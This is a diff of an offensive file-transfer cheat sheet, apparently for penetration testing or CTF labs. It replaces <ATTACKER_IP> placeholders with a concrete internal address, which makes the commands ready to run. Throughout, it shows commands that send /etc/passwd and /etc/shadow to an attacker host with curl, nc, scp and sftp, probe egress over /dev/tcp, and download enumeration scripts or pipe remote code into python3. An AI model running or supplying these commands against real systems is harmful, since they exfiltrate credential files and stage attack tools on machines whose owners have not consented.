@@ -26,8 +26,8 @@ Establish a reliable data transfer channel between an attacker-controlled machin
 which curl wget python python3 nc scp sftp socat ftp
 
 # Test network egress to attacker machine (Port 80, 443, 22, 8000)
-timeout 2 bash -c 'echo > /dev/tcp/<ATTACKER_IP>/80' && echo "Port 80 OPEN"
-timeout 2 bash -c 'echo > /dev/tcp/<ATTACKER_IP>/443' && echo "Port 443 OPEN"
+timeout 2 bash -c 'echo > /dev/tcp/172.16.5.200/80' && echo "Port 80 OPEN"
+timeout 2 bash -c 'echo > /dev/tcp/172.16.5.200/443' && echo "Port 443 OPEN"
 ```
 
 ## Manual
@@ -135,7 +135,7 @@ wget -qO- https://example.com/script.py | python3
 ```bash
 # Attacker setup: python3 -m uploadserver 443 --server-certificate server.pem
 # Target execution (curl POST):
-curl -k -X POST https://<ATTACKER_IP>/upload -F 'files=@/etc/passwd' -F 'files=@/etc/shadow'
+curl -k -X POST https://172.16.5.200/upload -F 'files=@/etc/passwd' -F 'files=@/etc/shadow'
 ```
 
 ---
@@ -149,24 +149,24 @@ curl -k -X POST https://<ATTACKER_IP>/upload -F 'files=@/etc/passwd' -F 'files=@
 
 ```bash
 # Download single file
-scp user@<ATTACKER_IP>:/path/to/nc.exe /tmp/
+scp user@172.16.5.200:/path/to/nc.exe /tmp/
 
 # Download directory recursively
-scp -r user@<ATTACKER_IP>:/path/to/scripts/ /tmp/
+scp -r user@172.16.5.200:/path/to/scripts/ /tmp/
 
 # Use specific SSH key
-scp -i ~/.ssh/id_rsa user@<ATTACKER_IP>:/root/flag.txt .
+scp -i ~/.ssh/id_rsa user@172.16.5.200:/root/flag.txt .
 ```
 
 ### UPLOAD
 
 ```bash
 # Upload file to attacker machine
-scp /etc/passwd user@<ATTACKER_IP>:/home/user/
+scp /etc/passwd user@172.16.5.200:/home/user/
 
 # Interactive SFTP batch mode
 echo "put /tmp/loot.zip" > sftp_batch.txt
-sftp -b sftp_batch.txt user@<ATTACKER_IP>
+sftp -b sftp_batch.txt user@172.16.5.200
 ```
 
 ---
@@ -183,7 +183,7 @@ sftp -b sftp_batch.txt user@<ATTACKER_IP>
 nc -l -p 8000 < file_to_send.txt
 
 # Target: Receive the file
-nc <ATTACKER_IP> 8000 > received_file.txt
+nc 172.16.5.200 8000 > received_file.txt
 ```
 
 ### UPLOAD (Target pushes to Attacker)
@@ -193,11 +193,11 @@ nc <ATTACKER_IP> 8000 > received_file.txt
 nc -l -p 8000 > received_loot.txt
 
 # Target: Send the file
-nc <ATTACKER_IP> 8000 < /etc/shadow
+nc 172.16.5.200 8000 < /etc/shadow
 ```
 
 > [!TIP]  
-> Use `pv` (Pipe Viewer) if available to monitor transfer progress: `pv file.txt | nc <IP> 8000`
+> Use `pv` (Pipe Viewer) if available to monitor transfer progress: `pv file.txt | nc 172.16.5.25 8000`
 
 ---
 
@@ -210,10 +210,10 @@ nc <ATTACKER_IP> 8000 < /etc/shadow
 
 ```bash
 # 1. Open file descriptor 3 to the attacker's web server
-exec 3<>/dev/tcp/<ATTACKER_IP>/80
+exec 3<>/dev/tcp/172.16.5.200/80
 
 # 2. Send raw HTTP GET request
-echo -e "GET /LinEnum.sh HTTP/1.1\nHost: <ATTACKER_IP>\nConnection: close\n\n" >&3
+echo -e "GET /LinEnum.sh HTTP/1.1\nHost: 172.16.5.200\nConnection: close\n\n" >&3
 
 # 3. Read response, strip HTTP headers, and save to file
 cat <&3 | sed '1,/^$/d' > /tmp/LinEnum.sh
